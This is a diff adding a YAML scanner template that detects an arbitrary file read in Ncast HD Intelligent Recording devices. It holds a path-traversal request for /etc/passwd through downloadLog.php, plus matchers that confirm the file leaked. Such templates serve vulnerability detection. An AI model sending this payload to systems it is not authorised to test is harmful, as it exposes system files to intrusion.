@@ -1,0 +1,27 @@
+id: ncast-lfi
+info:
+  name: Ncast HD Intelligent Recording - Arbitrary File Reading
+  severity: high
+  tags:
+  - ncast
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/developLog/downloadLog.php?name=../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: word
+    part: all
+    condition: or
+    words:
+    - application/force-download
+  - type: status
+    status:
+    - 200
